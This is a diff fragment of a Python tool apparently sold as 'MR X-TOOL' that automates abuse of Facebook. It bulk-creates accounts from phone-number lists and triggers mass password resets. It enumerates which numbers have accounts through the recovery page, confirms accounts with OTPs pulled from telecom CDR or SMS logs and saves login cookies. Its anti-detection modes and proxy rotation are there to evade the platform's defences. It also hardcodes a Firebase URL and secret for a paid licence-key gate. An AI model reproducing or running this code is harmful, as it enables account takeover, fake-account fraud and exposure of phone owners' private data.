+                if result in ("success","otp_required"): state["success"] += 1
+                else: state["failed"] += 1
+        smart_delay(state["anti_mode"])
+
+def worker_find_valid(numbers_chunk):
+    for number in numbers_chunk:
+        log_info(f"Checking: {number}")
+        try:
+            headers  = build_headers(state["anti_mode"])
+            url      = get_recover_url()
+            r, sess  = safe_get(url, headers)
+            if not r:
+                with state["lock"]: state["failed"] += 1
+                continue
+
+            lsd     = extract_token(r.text,"lsd")
+            payload = {"lsd":lsd,"email":number,"did_submit":"Search"}
+            r2      = safe_post(url, payload, headers, sess)
+            if not r2:
+                with state["lock"]: state["failed"] += 1
+                continue
+
+            resp        = r2.text.lower()
+            is_valid    = any(x in resp for x in ["your account","send code","send sms","we found","reset your password","recovery","continue as"])
+            is_notfound = any(x in resp for x in ["no account","couldn't find","not found","no facebook account"])
+
+            if is_valid and not is_notfound:
+                log_success(f"✅ VALID: {number}")
+                with state["lock"]:
+                    state["success"] += 1
+                    state["valid_numbers"].append(number)
+                    vf = state.get("ns_tool_file","")
+                    if vf:
+                        with open(vf,"a") as f:
+                            f.write(number + "\n")
+                print(f"{G}  ┌─────────────────────────────┐{RE}")
+                print(f"{G}  │  ✅ FOUND: {number:<18}│{RE}")
+                print(f"{G}  └─────────────────────────────┘{RE}")
+            elif is_notfound:
+                log_warn(f"❌ No account: {number}")
+                with state["lock"]: state["skipped"] += 1
+            else:
+                log_warn(f"⚠️  Unknown: {number}")
+                with state["lock"]: state["failed"] += 1
+
+        except Exception as e:
+            log_fail(f"{number} → Error: {e}")
+            with state["lock"]: state["failed"] += 1
+
+        smart_delay(state["anti_mode"])
+
+def worker_confirm(pairs_chunk):
+    for serial, (number, otp) in pairs_chunk:
+        log_info(f"[#{serial}] Confirming: {number} | OTP: {otp}")
+        fb_confirm_account(number, otp, serial)
+        smart_delay(state["anti_mode"])
+
+# ─────────────────────────────────────────
+#  SPLIT LIST
+# ─────────────────────────────────────────
+def split_list(lst, n):
+    k, m = divmod(len(lst), n)
+    return [lst[i*k+min(i,m):(i+1)*k+min(i+1,m)] for i in range(n)]
+
+# ─────────────────────────────────────────
+#  OTP CONVERTER
+# ─────────────────────────────────────────
+import re as _re
+
+# Known service OTP patterns — number first, then OTP extracted from SMS text
+OTP_PATTERNS = [
+    # Facebook
+    (_re.compile(r'Facebook[^\d]*(\d{4,8})', _re.I),                        "Facebook"),
+    # IMO: "imo verification code: XXXX" or "imo verification code is XXXX"
+    (_re.compile(r'imo[^\d]*(?:verification code|code)(?:[:\s]+is\s+|[:\s]+)(\d{4,8})', _re.I), "IMO"),
+    # XING / generic "is your verification code"
+    (_re.compile(r'(\d{4,8})\s+is your (?:verification )?code', _re.I),     "XING/Other"),
+    # Microsoft / Chinese OTP: 验证码 XXXXXX
+    (_re.compile(r'(?:验证码|验证号)[^\d]*(\d{4,8})', _re.I),                "Microsoft"),
+    # Generic "code: XXXX" or "code XXXX"
+    (_re.compile(r'(?:verification code|your code)[:\s]+(\d{4,8})', _re.I), "Generic"),
+    # Last resort: standalone 4-8 digit number
+    (_re.compile(r'\b(\d{4,8})\b'),                                          "Generic"),
+]
+
+def extract_otp_from_sms(sms_text):
+    """Try each pattern in order, return first match."""
+    for pat, label in OTP_PATTERNS:
+        m = pat.search(sms_text)
+        if m:
+            return m.group(1), label
+    return None, None
+
+def normalize_number(raw):
+    """Ensure number starts with + and has only digits after."""
+    num = _re.sub(r'[^\d+]', '', raw.strip())
+    if not num.startswith('+'):
+        num = '+' + num
+    return num if len(num) >= 7 else None
+
+def parse_cdr_tsv(lines):
+    """
+    Parse tab-separated CDR report.
+    Columns (0-indexed): 0=Date, 1=Range, 2=Number, 3=CLI, 4=SMS, ...
+    Returns list of (number, otp, service, sms_text)
+    """
+    results = []
+    seen    = set()  # deduplicate number|otp
+    for line in lines:
+        line = line.strip()
+        if not line or line.startswith("Date\t"):
+            continue
+        cols = line.split("\t")
+        if len(cols) < 5:
+            continue
+        raw_number = cols[2].strip()
+        sms_text   = cols[4].strip()
+        number     = normalize_number(raw_number)
+        if not number:
+            continue
+        otp, service = extract_otp_from_sms(sms_text)
+        if not otp:
+            continue
+        key = f"{number}|{otp}"
+        if key in seen:
+            continue
+        seen.add(key)
+        results.append((number, otp, service or "Unknown", sms_text))
+    return results
+
+def parse_free_text(lines):
+    """
+    Fallback: scan any text file line-by-line.
+    Look for a phone number + OTP somewhere on the same line or adjacent.
+    """
+    results = []
+    seen    = set()
+    phone_pat = _re.compile(r'(\+?\d[\d\s\-]{6,14}\d)')
+    for line in lines:
+        line = line.strip()
+        if not line:
+            continue
+        phones = phone_pat.findall(line)
+        otp, service = extract_otp_from_sms(line)
+        if not otp:
+            continue
+        for raw in phones:
+            number = normalize_number(raw)
+            if not number or len(number) < 8:
+                continue
+            key = f"{number}|{otp}"
+            if key in seen:
+                continue
+            seen.add(key)
+            results.append((number, otp, service or "Unknown", line))
+    return results
+
+def run_otp_converter():
+    banner()
+    print(f"{M}{'═'*52}{RE}")
+    print(f"{C}  OTP CONVERTER — CDR Report → number|otp{RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"{Y}  Supports: Tab-separated CDR, free-text SMS logs{RE}")
+    print(f"{Y}  Services: Facebook, Microsoft, IMO, XING, any OTP{RE}\n")
+
+    path = input(f"{W}  Enter CDR/SMS file path: {RE}").strip()
+    if not os.path.exists(path):
+        log_fail(f"File not found: {path}"); return
+
+    with open(path, "r", encoding="utf-8", errors="ignore") as f:
+        lines = f.readlines()
+
+    log_info(f"Loaded {len(lines)} lines from {path}")
+
+    # Try TSV first (has tabs), fallback to free-text
+    has_tabs = any("\t" in l for l in lines[:5])
+    if has_tabs:
+        log_info("Detected: Tab-separated CDR format")
+        results = parse_cdr_tsv(lines)
+    else:
+        log_info("Detected: Free-text format")
+        results = parse_free_text(lines)
+
+    if not results:
+        log_fail("No OTP pairs found in file.")
+        return
+
+    # ── FILTER BY SERVICE (optional) ──
+    services = sorted(set(r[2] for r in results))
+    print(f"\n{M}{'═'*52}{RE}")
+    print(f"{C}  FILTER BY SERVICE (optional){RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"  {G}[0]{RE} All services ({len(results)} pairs)")
+    for i, svc in enumerate(services, 1):
+        count = sum(1 for r in results if r[2] == svc)
+        print(f"  {Y}[{i}]{RE} {svc} ({count} pairs)")
+    fc = input(f"\n{W}  Select filter [0-{len(services)}]: {RE}").strip()
+    try:
+        fidx = int(fc)
+        if fidx > 0:
+            chosen_svc = services[fidx - 1]
+            results    = [r for r in results if r[2] == chosen_svc]
+            log_info(f"Filtered to: {chosen_svc} — {len(results)} pairs")
+    except:
+        log_info("No filter — using all")
+
+    # ── OUTPUT FILE ──
+    out_file = f"OTP_Converted_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+    print(f"\n{M}{'═'*52}{RE}")
+    print(f"{C}  PREVIEW (first 10 pairs){RE}")
+    print(f"{M}{'═'*52}{RE}")
+
+    lines_out = []
+    for number, otp, service, sms in results:
+        line_out = f"{number}|{otp}"
+        lines_out.append(line_out)
+
+    for preview in lines_out[:10]:
+        print(f"  {G}{preview}{RE}")
+
+    if len(lines_out) > 10:
+        print(f"  {Y}  ... and {len(lines_out)-10} more{RE}")
+
+    print(f"\n{M}{'═'*52}{RE}")
+    confirm = input(f"{G}  Save {len(lines_out)} pairs to {out_file}? [y/n]: {RE}").strip().lower()
+    if confirm != "y":
+        print(f"{R}  Cancelled.{RE}"); return
+
+    with open(out_file, "w", encoding="utf-8") as f:
+        f.write("\n".join(lines_out) + "\n")
+
+    print(f"""
+{M}╔══════════════════════════════════════╗
+{M}║{W}      OTP CONVERTER — DONE            {M}║
+{M}╠══════════════════════════════════════╣
+{M}║{G}  ✅ Pairs saved : {len(lines_out):<21}{M}║
+{M}║{C}  📁 Output file : {out_file[:21]:<21}{M}║
+{M}╚══════════════════════════════════════╝{RE}
+""")
+    log_info(f"Saved: {out_file}")
+
+# ─────────────────────────────────────────
+#  RESULTS
+# ─────────────────────────────────────────
+def show_results():
+    print(f"""
+{M}╔══════════════════════════════════════╗
+{M}║{W}         RESULTS SUMMARY              {M}║
+{M}╠══════════════════════════════════════╣
+{M}║{G}  ✅ Success  : {state['success']:<22}{M}║
+{M}║{R}  ❌ Failed   : {state['failed']:<22}{M}║
+{M}║{Y}  ⏭  Skipped  : {state['skipped']:<22}{M}║
+{M}╚══════════════════════════════════════╝{RE}
+""")
+    log_file = f"olla_log_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+    with open(log_file,"w") as f:
+        f.write("\n".join(state["log"]))
+    log_info(f"Log saved: {log_file}")
+
+# ─────────────────────────────────────────
+#  SETUP WIZARD
+# ─────────────────────────────────────────
+def setup():
+    banner()
+
+    # ── STEP 1: MODE ──
+    print(f"{M}{'═'*52}{RE}")
+    print(f"{C}  STEP 1 — SELECT MODE{RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"  {G}[1]{RE} FB Account Create")
+    print(f"  {B}[2]{RE} Forgot Password / Reset")
+    print(f"  {Y}[3]{RE} Auto Detect (check → create/forgot)")
+    print(f"  {M}[4]{RE} Find Valid Accounts")
+    print(f"  {C}[5]{RE} Account Confirm (number|otp → login → save cookie)")
+    print(f"  {R}[6]{RE} OTP Converter (CDR report → number|otp format)")
+
+    mc = input(f"\n{W}  Select [1/2/3/4/5/6]: {RE}").strip()
+    if mc == "6":
+        run_otp_converter()
+        sys.exit(0)
+    state["mode"] = {"1":"create","2":"forgot","3":"auto","4":"find_valid","5":"confirm"}.get(mc,"create")
+    log_info(f"Mode: {state['mode']}")
+
+    # ── STEP 2: FILE ──
+    print(f"\n{M}{'═'*52}{RE}")
+    if state["mode"] == "confirm":
+        print(f"{C}  STEP 2 — CONFIRM FILE PATH{RE}")
+        print(f"{M}{'═'*52}{RE}")
+        print(f"{Y}  Format per line: +60162252332|046812{RE}")
+        print(f"{Y}  (number|otp){RE}\n")
+        path  = input(f"{W}  Enter file path: {RE}").strip()
+        pairs = load_confirm_file(path)
+        if not pairs:
+            log_fail("No valid pairs loaded. Exiting."); sys.exit(1)
+        state["numbers"]     = pairs
+        state["number_file"] = path
+        numbers              = pairs
+    else:
+        print(f"{C}  STEP 2 — NUMBER FILE PATH{RE}")
+        print(f"{M}{'═'*52}{RE}")
+        print(f"{Y}  Example: numbers.txt  or  /sdcard/nums.txt{RE}\n")
+        path    = input(f"{W}  Enter path: {RE}").strip()
+        numbers = load_numbers(path)
+        if not numbers:
+            log_fail("No numbers loaded. Exiting."); sys.exit(1)
+        state["numbers"]     = numbers
+        state["number_file"] = path
+
+    # ── STEP 3: COUNTRY (create/auto only) ──
+    country = "Bangladesh"
+    if state["mode"] in ("create","auto"):
+        print(f"\n{M}{'═'*52}{RE}")
+        print(f"{C}  STEP 3 — SELECT COUNTRY{RE}")
+        print(f"{M}{'═'*52}{RE}")
+        countries = sorted(COUNTRY_REGION.keys())
+        for i,c in enumerate(countries,1):
+            print(f"  {Y}[{i:>3}]{RE} {c:<30} {G}{COUNTRY_REGION[c]}{RE}")
+        ci = input(f"\n{W}  Enter country number: {RE}").strip()
+        try:
+            country = countries[int(ci)-1]
+            log_info(f"Country: {country} ({COUNTRY_REGION[country]})")
+        except:
+            log_warn("Invalid — defaulting to Bangladesh")
+    state["country"] = country
+
+    # ── STEP 3b: PASSWORD FOR CREATED ACCOUNTS ──
+    if state["mode"] in ("create","auto"):
+        print(f"\n{M}{'═'*52}{RE}")
+        print(f"{C}  CREATE PASSWORD{RE}")
+        print(f"{M}{'═'*52}{RE}")
+        print(f"{Y}  This password will be set on ALL created accounts.{RE}")
+        print(f"{Y}  Leave blank = auto-generate random password per account.{RE}\n")
+        cpw = input(f"{W}  Enter password (or press Enter to auto-generate): {RE}").strip()
+        state["create_pass"] = cpw
+        if cpw:
+            log_info(f"Create password: {'*' * len(cpw)}")
+        else:
+            log_info("Create password: Auto-generated per account")
+
+    # ── STEP 3c: OTP RESEND (create/auto only) ──
+    if state["mode"] in ("create","auto"):
+        print(f"\n{M}{'═'*52}{RE}")
+        print(f"{C}  OTP RESEND COUNT{RE}")
+        print(f"{M}{'═'*52}{RE}")
+        print(f"{Y}  How many times to resend OTP after sending?{RE}")
+        print(f"{Y}  0 = no resend  |  Max recommended: 2{RE}\n")
+        ri = input(f"{W}  Resend count [0-5]: {RE}").strip()
+        try:
+            state["otp_resend"] = max(0, min(5, int(ri)))
+        except:
+            state["otp_resend"] = 0
+        log_info(f"OTP Resend: {state['otp_resend']}x")
+
+    # ── STEP 3c: CONFIRM PASSWORD (confirm mode only) ──
+    if state["mode"] == "confirm":
+        print(f"\n{M}{'═'*52}{RE}")
+        print(f"{C}  SET PASSWORD FOR ALL ACCOUNTS{RE}")
+        print(f"{M}{'═'*52}{RE}")
+        print(f"{Y}  This password will be set on ALL confirmed accounts{RE}\n")
+        pw = input(f"{W}  Enter new password: {RE}").strip()
+        if not pw:
+            log_fail("Password cannot be empty."); sys.exit(1)
+        state["confirm_pass"] = pw
+        log_info(f"Password set: {'*' * len(pw)}")
+
+    # ── STEP 3d: BROWSER UA ──
+    print(f"\n{M}{'═'*52}{RE}")
+    print(f"{C}  SELECT BROWSER (User-Agent){RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"  {G}[1]{RE} {W}Chrome Browser      {Y}← Recommended{RE}")
+    print(f"  {C}[2]{RE} {W}Kiwi Browser{RE}")
+    print(f"  {M}[3]{RE} {W}Opera Browser{RE}")
+    print(f"  {B}[4]{RE} {W}Safari Browser{RE}")
+    print(f"  {Y}[5]{RE} {W}Via Browser{RE}")
+    print(f"  {R}[6]{RE} {W}Samsung Browser{RE}")
+    print(f"  {G}[7]{RE} {W}DuckDuckGo Browser{RE}")
+    buc = input(f"\n{W}  Select [1-7]: {RE}").strip()
+    bua_map = {
+        "1":"chrome","2":"kiwi","3":"opera",
+        "4":"safari","5":"via","6":"samsung","7":"duckduckgo"
+    }
+    state["browser_ua"] = bua_map.get(buc, "chrome")
+    bua_labels = {
+        "chrome":"Chrome","kiwi":"Kiwi","opera":"Opera",
+        "safari":"Safari","via":"Via","samsung":"Samsung","duckduckgo":"DuckDuckGo"
+    }
+    log_info(f"Browser UA: {bua_labels.get(state['browser_ua'], 'Chrome')}")
+
+    # ── STEP 4: ANTI-DETECTION ──
+    print(f"\n{M}{'═'*52}{RE}")
+    print(f"{C}  STEP 4 — ANTI-DETECTION MODE{RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"  {G}[1]{RE} Basic   — Rotating UA + delay")
+    print(f"  {B}[2]{RE} Medium  — UA + delay + session rotate + headers")
+    print(f"  {Y}[3]{RE} Max     — Full stealth (slowest but safest)")
+    ac = input(f"\n{W}  Select [1/2/3]: {RE}").strip()
+    state["anti_mode"] = {"1":1,"2":2,"3":3}.get(ac,1)
+    log_info(f"Anti-detection: Level {state['anti_mode']}")
+
+    # ── STEP 5: PROXY ──
+    print(f"\n{M}{'═'*52}{RE}")
+    print(f"{C}  STEP 5 — PROXY MODE{RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"  {G}[1]{RE} No Proxy (direct)")
+    print(f"  {B}[2]{RE} Load from file (proxy.txt)")
+    print(f"  {Y}[3]{RE} Auto fetch free proxies")
+    pc = input(f"\n{W}  Select [1/2/3]: {RE}").strip()
+    if pc == "2":
+        ppath = input(f"{W}  Enter proxy file path: {RE}").strip()
+        state["proxies"] = load_proxies_from_file(ppath)
+    elif pc == "3":
+        state["proxies"] = fetch_free_proxies()
+    else:
+        state["proxies"] = []
+        log_info("No proxy — direct connection")
+    if state["proxies"]:
+        log_info(f"Proxies ready: {len(state['proxies'])}")
+
+    # ── STEP 6: APP / ENDPOINT ──
+    print(f"\n{M}{'═'*52}{RE}")
+    print(f"{C}  STEP 6 — SELECT APP / TOOL{RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"  {G}[1]{RE} {W}Facebook  (FB4A)  {Y}← Android App API{RE}")
+    print(f"  {C}[2]{RE} {W}Messenger (Orca)  {Y}← Messenger App API{RE}")
+    print(f"  {M}[3]{RE} {W}FB Lite   (EMA)   {Y}← Lite App API{RE}")
+    print(f"  {B}[4]{RE} {W}Facebook  (iOS)   {Y}← iPhone App API{RE}")
+    print(f"  {G}[5]{RE} {W}mbasic.facebook.com  {Y}← Web (default){RE}")
+    print(f"  {Y}[6]{RE} {W}m.facebook.com       {Y}← Mobile Web{RE}")
+    print(f"  {R}[7]{RE} {W}www.facebook.com     {Y}← Desktop Web{RE}")
+    bc = input(f"\n{W}  Select [1-7]: {RE}").strip()
+    bmap = {
+        "1": "fb4a",
+        "2": "orca",
+        "3": "fblite",
+        "4": "ios",
+        "5": "mbasic",
+        "6": "mobile",
+        "7": "desktop",
+    }
+    state["browser"] = bmap.get(bc, "fb4a")
+    app_labels = {
+        "fb4a":"Facebook Android (FB4A)",
+        "orca":"Messenger (Orca)",
+        "fblite":"FB Lite (EMA)",
+        "ios":"Facebook iOS",
+        "mbasic":"mbasic web",
+        "mobile":"mobile web",
+        "desktop":"desktop web",
+    }
+    log_info(f"App/Tool: {app_labels.get(state['browser'], state['browser'])}")
+
+    # ── STEP 7: THREADS ──
+    print(f"\n{M}{'═'*52}{RE}")
+    print(f"{C}  STEP 7 — THREADS{RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"{Y}  Recommended: 1-5 for Termux | Total: {len(numbers)}{RE}\n")
+
+    if state["mode"] in ("create","find_valid"):
+        ti = input(f"{W}  Threads [1-10]: {RE}").strip()
+        try: state["threads_create"] = max(1,min(10,int(ti)))
+        except: state["threads_create"] = 1
+        state["threads"] = state["threads_create"]
+        log_info(f"Create threads: {state['threads_create']}")
+
+    elif state["mode"] == "forgot":
+        ti = input(f"{W}  Threads [1-10]: {RE}").strip()
+        try: state["threads_forgot"] = max(1,min(10,int(ti)))
+        except: state["threads_forgot"] = 1
+        state["threads"] = state["threads_forgot"]
+        log_info(f"Forgot threads: {state['threads_forgot']}")
+
+    elif state["mode"] == "auto":
+        print(f"{C}  Auto mode: create + forgot run simultaneously{RE}\n")
+        tc = input(f"{W}  Create threads [1-10]: {RE}").strip()
+        tf = input(f"{W}  Forgot threads [1-10]: {RE}").strip()
+        try: state["threads_create"] = max(1,min(10,int(tc)))
+        except: state["threads_create"] = 1
+        try: state["threads_forgot"] = max(1,min(10,int(tf)))
+        except: state["threads_forgot"] = 1
+        state["threads"] = state["threads_create"] + state["threads_forgot"]
+        log_info(f"Create: {state['threads_create']} | Forgot: {state['threads_forgot']}")
+
+    elif state["mode"] == "confirm":
+        ti = input(f"{W}  Confirm threads [1-10]: {RE}").strip()
+        try: state["threads_confirm"] = max(1,min(10,int(ti)))
+        except: state["threads_confirm"] = 1
+        state["threads"] = state["threads_confirm"]
+        log_info(f"Confirm threads: {state['threads_confirm']}")
+
+    # ── STEP 8: CONFIRM ──
+    amode_label = {1:"Basic",2:"Medium",3:"Max"}.get(state["anti_mode"],"Basic")
+    proxy_label = f"{len(state['proxies'])} proxies" if state["proxies"] else "No proxy"
+    _app_labels = {"fb4a":"FB4A (Android)","orca":"Orca (Messenger)","fblite":"EMA (FB Lite)","ios":"iOS Facebook","mbasic":"mbasic web","mobile":"mobile web","desktop":"desktop web"}
+    browser_display = _app_labels.get(state["browser"], state["browser"])
+    _bua_labels = {"chrome":"Chrome","kiwi":"Kiwi","opera":"Opera","safari":"Safari","via":"Via","samsung":"Samsung","duckduckgo":"DuckDuckGo"}
+    bua_display = _bua_labels.get(state.get("browser_ua","chrome"), "Chrome")
+    if state["mode"] == "auto":
+        thread_label = f"CR:{state['threads_create']} | FG:{state['threads_forgot']}"
+    elif state["mode"] == "forgot":
+        thread_label = f"Forgot: {state['threads_forgot']}"
+    elif state["mode"] == "confirm":
+        thread_label = f"Confirm: {state['threads_confirm']}"
+    else:
+        thread_label = f"Create: {state['threads_create']}"
+
+    extra = ""
+    if state["mode"] in ("create","auto"):
+        pw_display = ('*'*len(state['create_pass'])) if state['create_pass'] else "Auto-generated"
+        extra  = f"\n{M}║{C}  Password     : {Y}{pw_display:<29}{M}║"
+        extra += f"\n{M}║{C}  OTP Resend   : {Y}{state['otp_resend']}x{'':<26}{M}║"
+    if state["mode"] == "confirm":
+        extra = f"\n{M}║{C}  New Password : {Y}{'*'*len(state['confirm_pass']):<29}{M}║"
+
+    print(f"""
+{M}╔══════════════════════════════════════════════╗
+{M}║{W}           CONFIGURATION SUMMARY             {M}║
+{M}╠══════════════════════════════════════════════╣
+{M}║{C}  Mode         : {Y}{state['mode']:<29}{M}║
+{M}║{C}  Entries      : {Y}{len(numbers):<29}{M}║
+{M}║{C}  Country      : {Y}{country:<29}{M}║
+{M}║{C}  Anti-Detect  : {Y}{amode_label:<29}{M}║
+{M}║{C}  Proxy        : {Y}{proxy_label:<29}{M}║
+{M}║{C}  App/Tool     : {Y}{browser_display:<29}{M}║
+{M}║{C}  Browser UA   : {Y}{bua_display:<29}{M}║
+{M}║{C}  Threads      : {Y}{thread_label:<29}{M}║{extra}
+{M}╚══════════════════════════════════════════════╝{RE}
+""")
+    confirm = input(f"{G}  ✅ Confirm and START? [y/n]: {RE}").strip().lower()
+    if confirm != "y":
+        print(f"{R}  Cancelled.{RE}"); sys.exit(0)
+
+# ═══════════════════════════════════════════
+#  KEY SYSTEM (built-in)
+# ═══════════════════════════════════════════
+_FIREBASE_URL    = os.environ.get("MR_FIREBASE_URL",    "https://nsfbtool-default-rtdb.firebaseio.com")
+_FIREBASE_SECRET = os.environ.get("MR_FIREBASE_SECRET", "bNrIkKJd76rtUQQ26DI21KxlMy4vOltw3mzP8aQp")
+_KEYS_PATH       = "/keys"
+_LOCAL_CACHE     = os.path.join(os.path.dirname(os.path.abspath(__file__)), ".mr_key_cache.json")
+
+def _fb_url(node=""):
+    return f"{_FIREBASE_URL}{_KEYS_PATH}/{node}.json?auth={_FIREBASE_SECRET}"
+
+def _fb_get(node=""):
+    try:
+        r = requests.get(_fb_url(node), timeout=10)
+        if r.status_code == 200:
+            return r.json()
+    except:
+        pass
+    return None
+
+def _fb_patch(node, data):
+    try:
+        requests.patch(_fb_url(node), json=data, timeout=10)
+    except:
+        pass
+
+def _key_node(key):
+    return key.strip().upper().replace("-", "_")
+
+def _get_device_id():
+    import socket, getpass
+    raw = f"{socket.gethostname()}_{getpass.getuser()}"
+    return hashlib.md5(raw.encode()).hexdigest()[:16]
+
+def _save_cache(key, record):
+    try:
+        with open(_LOCAL_CACHE, "w") as f:
+            json.dump({"key": key, "record": record}, f)
+    except:
+        pass
+
+def _load_cache():
+    try:
+        if os.path.exists(_LOCAL_CACHE):
+            with open(_LOCAL_CACHE) as f:
+                return json.load(f)
+    except:
+        pass
+    return {}
+
+def _clear_cache():
+    try:
+        if os.path.exists(_LOCAL_CACHE):
+            os.remove(_LOCAL_CACHE)
+    except:
+        pass
+
+def verify_key(key):
+    key    = key.strip().upper()
+    node   = _key_node(key)
+    record = _fb_get(node)
+
+    if record is None:
+        cache = _load_cache()
+        if cache.get("key") == key and cache.get("record"):
+            rec = cache["record"]
+            try:
+                exp = datetime.strptime(rec["expires_at"], "%Y-%m-%d %H:%M:%S")
+                now = datetime.utcnow()
+                if now > exp:
+                    _clear_cache()
+                    return {"valid": False, "reason": "expired"}
+                return {"valid": True, "offline": True,
+                        "user_name": rec.get("user_name",""),
+                        "expires_at": rec["expires_at"],
+                        "days_left": (exp - now).days,
+                        "is_trial":  rec.get("is_trial", False)}
+            except:
+                pass
+        return {"valid": False, "reason": "not_found"}
+
+    if record.get("revoked"):
+        _clear_cache()
+        return {"valid": False, "reason": "revoked"}
+
+    try:
+        exp = datetime.strptime(record["expires_at"], "%Y-%m-%d %H:%M:%S")
+        now = datetime.utcnow()
+        if now > exp:
+            return {"valid": False, "reason": "expired"}
+        days_left = (exp - now).days
+    except:
+        return {"valid": False, "reason": "invalid_record"}
+
+    device_id = _get_device_id()
+    if not record.get("activated"):
+        _fb_patch(node, {
+            "activated":    True,
+            "activated_at": now.strftime("%Y-%m-%d %H:%M:%S"),
+            "device_id":    device_id,
+        })
+    else:
+        stored = record.get("device_id", "")
+        if stored and stored != device_id:
+            return {"valid": False, "reason": "device_mismatch"}
+
+    _save_cache(key, record)
+    return {
+        "valid":      True,
+        "user_name":  record.get("user_name",""),
+        "user_email": record.get("user_email",""),
+        "expires_at": record["expires_at"],
+        "days_left":  days_left,
+        "device_id":  device_id,
+        "is_trial":   record.get("is_trial", False),
+    }
+
+# ─────────────────────────────────────────
+#  ACTIVATION KEY GATE
+# ─────────────────────────────────────────
+def activation_gate():
+    """Show key prompt before setup. Blocks if key invalid."""
+
+    banner()
+    print(f"{M}{'═'*52}{RE}")
+    print(f"{C}  🔐  MR X-TOOL — ACTIVATION REQUIRED{RE}")
+    print(f"{M}{'═'*52}{RE}")
+    print(f"{Y}  Format : MR-XXXX-XXXX-XXXX{RE}")
+    print(f"{Y}  Contact: @deveyasin11 on Telegram to get key{RE}\n")
+
+    for attempt in range(3):
+        key = input(f"{W}  Enter Activation Key: {RE}").strip()
+        if not key:
+            continue
+
+        print(f"{C}  ⏳ Verifying...{RE}")
+        result = verify_key(key)
+
+        if result.get("valid"):
+            user  = result.get("user_name","User")
+            exp   = result.get("expires_at","")
+            left  = result.get("days_left", 0)
+            offl  = "  [offline cache]" if result.get("offline") else ""
+            # determine tier label
+            is_trial = result.get("is_trial", False)
+            tier_label = f"{Y}🆓 FREE TRIAL" if is_trial else f"{M}⭐ PREMIUM"
+            tier_bar   = f"{Y}  ══ FREE TRIAL ACTIVE ══" if is_trial else f"{M}  ══ PREMIUM USER ══════"
+
+            print(f"""
+{M}╔══════════════════════════════════════════════╗
+{M}║{G}  ✅  KEY VERIFIED — WELCOME!                 {M}║
+{M}╠══════════════════════════════════════════════╣
+{M}║{C}  User     : {W}{user:<33}{M}║
+{M}║{C}  Expires  : {W}{exp:<33}{M}║
+{M}║{C}  Days Left: {W}{str(left)+' days'+offl:<33}{M}║
+{M}║{C}  Status   : {tier_label:<42}{M}║
+{M}╠══════════════════════════════════════════════╣
+{M}║{tier_bar:<54}{M}║
+{M}╚══════════════════════════════════════════════╝{RE}
+""")
+            time.sleep(1.5)
+            return   # ✅ pass through
+
+        # failed
+        reason_map = {
+            "not_found"      : "Key not found. Check spelling.",
+            "expired"        : "Key has expired. Contact admin for renewal.",
+            "revoked"        : "Key has been revoked. Contact admin.",
+            "device_mismatch": "Key is activated on another device.",
+            "invalid_record" : "Invalid key record. Contact admin.",
+        }
+        reason = reason_map.get(result.get("reason",""), "Invalid key.")
+        print(f"{R}  ❌ {reason} (Attempt {attempt+1}/3){RE}\n")
+
+    print(f"{R}  ❌ Too many failed attempts. Exiting.{RE}")
+    sys.exit(1)
+
+# ─────────────────────────────────────────
+#  MAIN RUN
+# ─────────────────────────────────────────
+def run():
+    activation_gate()   # ← key check first
+    setup()
+    banner()
+    # ── status bar (like the screenshot) ──
+    total = len(state["numbers"])
+    mode_label = state["mode"].upper().replace("_"," ")
+    print(f"{Y}[=]{RE} TOTAL ACCOUNTS : {C}{total}{RE}")
+    print(f"{Y}[=]{RE} SELECTED MODE  : {C}{mode_label}{RE}")
+    print(f"{Y}[=]{RE} ANTI-DETECT    : {C}Level {state['anti_mode']}{RE}")
+    print()
+    log_info(f"🚀 MR X-TOOL — {mode_label} | Anti-Detect L{state['anti_mode']}")
+
+    all_threads = []
+
+    if state["mode"] == "create":
+        log_info(f"Numbers: {len(state['numbers'])} | Threads: {state['threads_create']}")
+        cf = f"NS_Created_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+        state["created_file"] = cf
+        open(cf,"w").close()
+        log_info(f"📁 Saving created accounts → {cf}")
+        log_info(f"  Format: number|password|name")
+        for chunk in split_list(state["numbers"], state["threads_create"]):
+            if chunk:
+                t = threading.Thread(target=worker_create, args=(chunk, state["country"]), daemon=True)
+                all_threads.append(t)
+
+    elif state["mode"] == "forgot":
+        log_info(f"Numbers: {len(state['numbers'])} | Threads: {state['threads_forgot']}")
+        for chunk in split_list(state["numbers"], state["threads_forgot"]):
+            if chunk:
+                t = threading.Thread(target=worker_forgot, args=(chunk,), daemon=True)
+                all_threads.append(t)
+
+    elif state["mode"] == "auto":
+        cf = f"NS_Created_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+        state["created_file"] = cf
+        open(cf,"w").close()
+        log_info(f"📁 Saving created accounts → {cf}")
+        numbers  = state["numbers"]
+        total    = len(numbers)
+        tc       = state["threads_create"]
+        tf       = state["threads_forgot"]
+        ratio    = tc / (tc + tf)
+        split_at = max(1, int(total * ratio))
+        create_nums = numbers[:split_at]
+        forgot_nums = numbers[split_at:]
+        log_info(f"Auto → Create: {len(create_nums)} ({tc}t) | Forgot: {len(forgot_nums)} ({tf}t)")
+        for chunk in split_list(create_nums, tc):
+            if chunk:
+                t = threading.Thread(target=worker_create, args=(chunk, state["country"]), daemon=True)
+                all_threads.append(t)
+        for chunk in split_list(forgot_nums, tf):
+            if chunk:
+                t = threading.Thread(target=worker_forgot, args=(chunk,), daemon=True)
+                all_threads.append(t)
+
+    elif state["mode"] == "find_valid":
+        log_info(f"Numbers: {len(state['numbers'])} | Threads: {state['threads_create']}")
+        ns_file = f"NS Tool_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+        state["ns_tool_file"] = ns_file
+        open(ns_file,"w").close()
+        log_info(f"📁 Auto-saving valid numbers → {ns_file}")
+        for chunk in split_list(state["numbers"], state["threads_create"]):
+            if chunk:
+                t = threading.Thread(target=worker_find_valid, args=(chunk,), daemon=True)
+                all_threads.append(t)
+
+    elif state["mode"] == "confirm":
+        pairs    = state["numbers"]  # list of (number, otp)
